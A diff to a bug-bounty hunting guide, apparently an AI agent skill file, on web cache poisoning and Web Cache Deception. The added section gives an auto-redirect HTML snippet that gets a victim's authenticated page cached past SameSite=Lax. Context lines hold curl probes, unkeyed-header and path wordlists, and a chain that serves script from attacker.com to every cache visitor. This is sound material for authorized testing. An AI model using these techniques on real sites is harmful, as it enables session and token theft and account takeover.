@@ -1,6 +1,6 @@
 ---
 name: hunt-cache-poison
-description: Hunting skill for cache poison vulnerabilities. Built from 10 public bug bounty reports including X-Forwarded-Host poisoning, X-HTTP-Method-Override / GCS cache, reflected→stored XSS via cache, classic Omer-Gil Web Cache Deception, Cloudflare Cache Deception Armor bypass, session-token cache deception, Akamai hop-by-hop smuggling → server-side edge poisoning, and Kettle's 2024 path-normalization WCD against Cloudflare/Fastly/GCP. Host/X-Forwarded-Host injection that reaches app logic (reset-link poisoning, routing SSRF, OAuth issuer) no dedicated hunt-host-header is installed; use this skill for the cached case and `hunt-ssrf` when the header reaches an SSRF sink. Use when hunting cache poisoning, Web Cache Deception, CDN-fronted apps.
+description: Hunting skill for cache poison vulnerabilities. Built from 10 public bug bounty reports including X-Forwarded-Host poisoning, X-HTTP-Method-Override / GCS cache, reflected→stored XSS via cache, classic Omer-Gil Web Cache Deception, Cloudflare Cache Deception Armor bypass, session-token cache deception, Akamai hop-by-hop smuggling → server-side edge poisoning, and Kettle's 2024 path-normalization WCD against Cloudflare/Fastly/GCP. Host/X-Forwarded-Host injection that reaches app logic (reset-link poisoning, routing SSRF, OAuth issuer) is owned by `hunt-host-header`; use this skill for the cached case and `hunt-ssrf` when the header reaches an SSRF sink. Use when hunting cache poisoning, Web Cache Deception, CDN-fronted apps.
 sources: github, hackerone_public, portswigger_research, omergil_research, youstin_research
 report_count: 8
 ---
@@ -149,6 +149,15 @@ curl -s -b "session=YOUR_SESSION" \
 # Then fetch without auth from another client
 curl -s "https://target.com/account/profile.css"
 ```
+
+**Deliver the trigger past SameSite=Lax.** A session cookie with no explicit `SameSite` falls back to Lax in Chromium, which strips it from cross-site subresources (`<img>`, `fetch`, `<script>`), so the victim's authenticated page never reaches the cache. Top-level GET navigation is exempt, so serve an auto-redirect:
+
+```html
+<meta http-equiv="refresh" content="0; url=https://target.com/?cacheBuster=7f3a">
+<a href="https://target.com/?cacheBuster=7f3a">continue</a>
+```
+
+Use a fresh parameter per victim so their response lands under a new cache key, then request the same URL with no cookie and check for `X-Cache: HIT`. Absent-SameSite means Lax-by-default only in Chromium; Firefox and Safari apply their own defaults, so name the browser tested. Verified chain: tinopreter, "Cracking SameSite for a $2,000 Web Cache Deception" (29 May 2026), cached homepage with the logged-in user's JWT inside inline JS.
 
 **Force cache miss to test poison without hitting cached version:**
 ```bash
@@ -332,7 +341,7 @@ The following real, verified bug-bounty / coordinated-disclosure cases extend th
 ## Related Skills & Chains
 
 - **`hunt-xss`** — Cache poisoning is the multiplier that turns reflected XSS (low-severity self-inflicted) into stored XSS across every CDN-edge visitor. Chain primitive: `X-Forwarded-Host: attacker.com` poisons cached script src → cached response now contains `<script src="//attacker.com/x.js">` → every visitor to that CDN edge executes attacker JS, persistent for the full Cache-Control max-age.
-- **Request smuggling, `hunt-http-smuggling` not installed** : Smuggling bypasses front-end cache-key normalization and WAF stripping of poison headers, hitting the cache server directly. The nearest installed neighbour `hunt-websocket` covers handshake-layer Upgrade smuggling, not a validated cache-smuggling chain. Chain primitive: CL.TE smuggle delivers `X-Forwarded-Host: attacker.com` to the cache backend past the WAF that stripped it at the edge → poisoned entry stored under the victim's normal URL → de-sync poisoning where the smuggled request becomes the cached response for the next victim.
-- **Auth bypass, `hunt-auth-bypass` not installed** : Web Cache Deception turns authenticated pages into publicly-cached responses, leaking session-bound content to unauthenticated attackers. Use `hunt-oauth` for the ATO step and `triage-validation` for the severity gate. Chain primitive: `/account/profile.css` served as authenticated HTML, cached as static asset → attacker fetches same URL without auth and reads victim's email/tokens → session cookies in body → full ATO.
-- **Wordlist, `security-arsenal` not installed** : the unkeyed-header wordlist (`X-Forwarded-Host`, `X-Host`, `X-Forwarded-Server`, `X-HTTP-Host-Override`, `Forwarded`, `X-Original-URL`) and the WCD path-extension list (`.css`, `.js`, `.jpg`, `.ico`, `;.css`, `%2e%2ecss`) are in this skill. Also use `triage-validation` and `C:/Users/TUF-GAMING/AppData/Local/hermes/checklists/web-api-checklist.md`.
+- **Request smuggling, `hunt-http-smuggling`** : Smuggling bypasses front-end cache-key normalization and WAF stripping of poison headers, hitting the cache server directly. The nearest installed neighbour `hunt-websocket` covers handshake-layer Upgrade smuggling, not a validated cache-smuggling chain. Chain primitive: CL.TE smuggle delivers `X-Forwarded-Host: attacker.com` to the cache backend past the WAF that stripped it at the edge → poisoned entry stored under the victim's normal URL → de-sync poisoning where the smuggled request becomes the cached response for the next victim.
+- **Auth bypass, `hunt-auth-bypass`** : Web Cache Deception turns authenticated pages into publicly-cached responses, leaking session-bound content to unauthenticated attackers. Use `hunt-oauth` for the ATO step and `triage-validation` for the severity gate. Chain primitive: `/account/profile.css` served as authenticated HTML, cached as static asset → attacker fetches same URL without auth and reads victim's email/tokens → session cookies in body → full ATO.
+- **Wordlist, `security-arsenal`** : the unkeyed-header wordlist (`X-Forwarded-Host`, `X-Host`, `X-Forwarded-Server`, `X-HTTP-Host-Override`, `Forwarded`, `X-Original-URL`) and the WCD path-extension list (`.css`, `.js`, `.jpg`, `.ico`, `;.css`, `%2e%2ecss`) are in this skill. Also use `triage-validation` and `C:/Users/TUF-GAMING/AppData/Local/hermes/checklists/web-api-checklist.md`.
 - **`triage-validation`** — Run the Pre-Severity Gate before claiming Critical: the poisoned response MUST be reproducible from a separate IP/incognito without your poison headers. If only your own browser sees the effect, it's a self-cache and N/A.
